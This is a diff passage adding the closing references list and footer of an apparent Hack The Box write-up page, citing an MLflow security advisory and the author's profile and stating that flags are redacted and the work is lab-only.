+        <li><a href="https://github.com/advisories/GHSA-ghv6-9r9j-wh4j" rel="noopener">GitHub Advisory GHSA-ghv6-9r9j-wh4j</a> (MLflow, fixed in 2.14.0)</li>
+        <li><a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">My Hack The Box profile</a> (proof of solve)</li>
+      </ul>
+    </section>
+
+    <footer>
+      <span class="tag">Hack The Box</span><span class="tag">Medium</span><span class="tag">Linux</span>
+      <div style="margin-top:12px;">Posted by <strong>Svfear</strong>. Flags are redacted. Lab environment only: Hack The Box machines are legal practice targets.</div>
+    </footer>
+  </div>
+</body>
+</html>
